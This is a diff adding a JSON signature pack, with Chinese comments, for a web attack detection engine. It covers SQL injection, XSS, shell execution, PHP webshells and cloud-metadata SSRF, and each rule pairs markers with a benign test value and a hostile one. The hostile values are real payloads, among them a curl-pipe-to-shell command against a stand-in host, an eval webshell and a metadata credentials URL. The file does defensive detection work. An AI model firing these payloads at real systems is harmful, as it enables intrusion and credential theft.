@@ -1,0 +1,66 @@
+{
+  "kind": "semantic",
+  "version": "2026.12.14-1",
+  "description": "语义 / 危险词特征包样例。每条特征带标记词（markers）与一条正例、一条反例；正例必须被该特征的标记命中，反例必须一条标记都不命中。",
+  "engine": {
+    "minScore": 4,
+    "note": "minScore 与 internal/rules/engine.go 的 SemanticMinScore 同义：检测器得分 ≥ 该值才产出 Finding。",
+    "detectors": ["sqli", "xss", "rce", "lfi", "ssrf", "ssti", "xxe", "log4j", "deser", "webshell"]
+  },
+  "families": [
+    {
+      "id": "sqli-comment-bypass",
+      "label": "SQL 注入注释绕过形态",
+      "severity": "HIGH",
+      "score": 6,
+      "markers": ["/**/", "or 1=1", "information_schema", "%bf%27"],
+      "positive": {"where": "arg", "value": "1'/**/or/**/1=1--", "expect": "deny"},
+      "negative": {"where": "arg", "value": "create_time desc", "expect": "pass"}
+    },
+    {
+      "id": "sqli-time-based",
+      "label": "SQL 时间盲注函数",
+      "severity": "HIGH",
+      "score": 6,
+      "markers": ["sleep(", "benchmark(", "pg_sleep", "waitfor delay"],
+      "positive": {"where": "arg", "value": "1 and (select 1 from (select sleep(5))a)", "expect": "deny"},
+      "negative": {"where": "arg", "value": "timeout=5", "expect": "pass"}
+    },
+    {
+      "id": "xss-event-handler",
+      "label": "XSS 事件处理器注入",
+      "severity": "HIGH",
+      "score": 6,
+      "markers": ["onerror=", "onload=", "javascript:", "document.cookie"],
+      "positive": {"where": "arg", "value": "<img src=x onerror=alert(1)>", "expect": "deny"},
+      "negative": {"where": "arg", "value": "onload 事件在页面渲染后触发", "expect": "pass"}
+    },
+    {
+      "id": "rce-shell-invoke",
+      "label": "命令执行解释器调用",
+      "severity": "CRITICAL",
+      "score": 8,
+      "markers": ["/bin/sh -c", "/bin/bash -c", "cmd.exe /c", "powershell -enc", "/dev/tcp/"],
+      "positive": {"where": "header", "value": "/bin/sh -c 'curl http://x/a|sh'", "expect": "deny"},
+      "negative": {"where": "arg", "value": "cmd=/usr/local/bin/report.sh --date 2026-12-14", "expect": "pass"}
+    },
+    {
+      "id": "webshell-one-liner",
+      "label": "WebShell 一句话特征",
+      "severity": "CRITICAL",
+      "score": 8,
+      "markers": ["eval($_post", "assert($_request", "base64_decode(", "system($_get"],
+      "positive": {"where": "upload", "value": "<?php @eval($_POST['a']);?>", "expect": "deny"},
+      "negative": {"where": "arg", "value": "evaluate the quarterly report", "expect": "pass"}
+    },
+    {
+      "id": "ssrf-metadata",
+      "label": "SSRF 云元数据定向",
+      "severity": "CRITICAL",
+      "score": 8,
+      "markers": ["169.254.169.254", "security-credentials", "/latest/meta-data", "100.100.100.200"],
+      "positive": {"where": "arg", "value": "http://169.254.169.254/latest/meta-data/iam/security-credentials/", "expect": "deny"},
+      "negative": {"where": "arg", "value": "https://help.example.com/kb/network-cidr", "expect": "pass"}
+    }
+  ]
+}
